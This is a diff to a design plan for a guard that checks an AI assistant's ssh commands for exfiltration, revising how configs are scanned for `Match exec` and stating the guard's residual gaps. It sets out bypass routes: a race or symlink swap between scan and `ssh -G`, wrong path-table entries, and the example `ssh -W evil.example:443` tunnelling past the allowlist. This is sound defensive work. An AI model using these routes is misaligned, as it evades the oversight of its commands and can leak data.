@@ -500,7 +500,13 @@ Behaviour, in order:
    is stored in a form the search misses. A scanner that trusted it would clear
    the wrong file, and `ssh -G` would then read the real, unscanned one and
    execute any `Match exec` in it. That is the exact failure the scan exists to
-   prevent, and it is not fail-closed. So when the binary's prefix has no table
+   prevent, and it is not fail-closed. The confirmation is not independent proof,
+   either. Suppose a node's real compiled path is stored in a form the search
+   misses, and an unrelated string equals the table's entry. The scan then
+   accepts a path the binary does not use. That can only happen when the table
+   is wrong for that node, so confirming each table entry against the lab
+   nodes' binaries is a hard prerequisite (see Dependencies and Open question
+   #10). So when the binary's prefix has no table
    entry, when no candidate or several are found, or when the one candidate
    differs from the table's path, the path is not proven. The resolver then
    returns `[token]` (literal fallback, no `ssh -G` runs) instead of scanning a
@@ -577,13 +583,19 @@ Behaviour, in order:
      file is an absence, not a parse failure, and stays on this branch.
    The scan executes nothing; it only reads text. `ssh -G` is therefore only
    ever invoked on a config proven free of command-execution directives *at scan
-   time*, so resolution never runs an assistant-controlled command, and a config
-   that *does* carry one is **blocked**, never silently allowed through literal
-   fallback. This is the decisive mitigation the task requires: **no `ssh -G` on
-   configs that can execute commands, and no allow of a config that can.** The
-   "at scan time" qualifier matters when an earlier command on the same line
-   rewrites the config the real ssh then reads — see "Config-chain modification
-   earlier on the line" below.
+   time*, and a config that *does* carry one is **blocked**, never silently
+   allowed through literal fallback. This is the decisive mitigation the task
+   requires: **no `ssh -G` on configs that can execute commands, and no allow of
+   a config that can.** The "at scan time" qualifier matters in two ways. A
+   write by an earlier command on the same line is closed by "Config-chain
+   modification earlier on the line" below. A write that races from *outside*
+   the analysed line — a background process, a concurrent tool call, a symlink
+   swap between the scan and the `ssh -G` reread — is **not** closed by this
+   design as written: unless the approver requires the isolated-snapshot
+   closure of Open question #6, the claim that resolution never runs an
+   assistant-controlled command holds only for configs that do not change
+   between the two reads. The decision belongs in the plan before
+   implementation, and the matching success criterion is stated either way.
 4. **Run `ssh -G` with the forwarded options in their original command-line
    positions around `<alias-with-user@-but-without-:port>`** (see "Option region
    and order" under "Faithful resolution": options that preceded the
@@ -1650,7 +1662,15 @@ A reviewer confirms the task is done when:
   `~/.ssh/config`, which must still be **blocked**, not allowed by literal fallback —
   this is the allowlisted-literal bypass the static scan must close). Critically, the
   test confirms the `Match exec` command is **never executed** by resolution (e.g. a
-  `Match exec` that would `touch` a sentinel file leaves no sentinel). Only a
+  `Match exec` that would `touch` a sentinel file leaves no sentinel). This
+  "never executed" holds for a config that does not change between the scan and
+  `ssh -G`. Which form the concurrent-writer criterion takes depends on Open
+  question #6. If the snapshot is required, a test swaps a clean
+  `~/.ssh/config` for one carrying a sentinel-writing `Match exec` after the
+  scan and before `ssh -G`. That test must leave no sentinel, because `ssh -G`
+  reads the snapshot. If the race is accepted, the guard's design doc must state
+  the residual: a concurrent writer can make resolution run a config command.
+  No test then claims otherwise. Only a
   **genuinely absent** config chain (no user config, no system config, no `-F`, no
   `Include` match) falls back to the literal match; a config file that is present but
   cannot be fully read or confidently parsed **blocks** — tested with a config the
@@ -1885,6 +1905,13 @@ network tests). CI runs all `test_exfiltration_guard_*.py` modules via
   It is therefore a real dependency, recorded in the tracker task's `blocked_by`:
   the implementing job either waits for `6b5e109d` to close or folds the parser
   fix into the same change.
+- **Pre-implementation check (no tracker task yet):** confirm every
+  `_KNOWN_SSH_SYSCONF` entry against the `ssh`/`scp`/`sftp` binaries actually
+  installed on each lab node. For each node, record the binary's realpath, its
+  install prefix, and the embedded `/ssh_config` string. The plan's correctness
+  rests on this: a wrong entry lets the scan clear a file the binary never reads
+  (Open question #10). A node whose build does not match an entry resolves
+  nothing (literal fallback) until the table is corrected.
 - **Related (separate tasks):** the path-qualified ssh-family scan gap,
   `dfed2140-25dc-4290-b718-b41d0561236b`, and the bare untrusted-PATH ssh-family
   binary gap, `8a5be352-003a-4c2c-955d-5e913f4ca625`. This plan only guarantees
@@ -2320,6 +2347,9 @@ should decide deliberately.
    to require the snapshot now or accept the residual race as a documented limit
    (the snapshot adds per-resolution copy cost and must reproduce OpenSSH's
    include/relative-path resolution into the snapshot tree, which is non-trivial).
+   Resolver step 3 and the `Match exec` success criterion are written to depend
+   on this answer. The plan does not claim an unconditional "never executes"
+   guarantee until the snapshot is chosen.
 7. **The SSH forwarding/control options tunnel past the allowlist.** `-W`,
    `-L`, `-R`, `-D` and the control-socket `-O`/`-S` route or tunnel traffic to
    endpoints the guard never checks: `ssh -W evil.example:443 amd-halo` reaches
@@ -2382,8 +2412,10 @@ should decide deliberately.
     because neither path can be queried without executing something (`ssh -v -G`
     prints the config files it reads, but it evaluates `Match exec` while doing so).
     Since decision #45 the search only confirms a path. The sibling-`ssh` rule and
-    the `_KNOWN_SSH_SYSCONF` table are what establish it, so an unrelated sole
-    candidate can no longer misdirect the scan. Two costs remain for the approver.
+    the `_KNOWN_SSH_SYSCONF` table are what establish it. So an unrelated sole
+    candidate that *differs* from the table can no longer misdirect the scan; one
+    that *equals* a wrong table entry still can (below). Two costs remain for the
+    approver.
     First, a build that stores the path unusually (split strings, compressed
     sections), an unrelated extra string ending in `/ssh` or `/ssh_config`, or an
     install prefix with no table entry puts every alias on that node back to
